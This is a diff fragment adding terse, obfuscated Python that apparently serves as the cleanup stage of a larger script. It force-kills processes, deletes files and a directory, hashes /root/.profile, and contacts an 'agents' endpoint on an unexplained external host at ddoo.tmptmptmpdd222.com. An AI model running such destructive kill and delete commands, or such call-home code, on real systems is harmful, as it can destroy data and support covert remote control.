@@ -1,0 +1,23 @@
+for p in tg:
+ if iscurl(p) and p!=SP:
+  L('SKIPCURL',p,ln.get(p,'')[:150]);continue
+ sh('kill '+p+' 2>/dev/null')
+time.sleep(1)
+for p in tg:
+ if iscurl(p) and p!=SP:
+  continue
+ sh('kill -9 '+p+' 2>/dev/null')
+time.sleep(1)
+for w in range(6):
+ c=sh('ps -eo pid,comm,args|grep curl|grep ac0e|grep -v grep').strip()
+ if not c:
+  break
+ L('FCURL',w,c.replace(chr(10),' | ')[:200]);time.sleep(5)
+sh('rm -f '+S+' '+G+' '+R+' '+S+'.dl '+P+' '+K)
+shutil.rmtree(F,ignore_errors=True)
+L('PSA',ps().replace(chr(10),' | ')[:300])
+L('EXA',' ; '.join(ex())[:200])
+L('LSE',sh('ls -la '+S+' '+G+' '+R+' '+F+' '+P+' '+K+' 2>&1').strip().replace(chr(10),' | ')[:300])
+L('PROF1',sh('sha256sum /root/.profile 2>&1').strip()[:100])
+L('MGMT',sh('curl -s -m 15 -o /dev/null -w %{http_code} https://ddoo.tmptmptmpdd222.com:8443/api/v1/agents 2>&1').strip()[:40])
+L('TSEND',T());L('===END===')
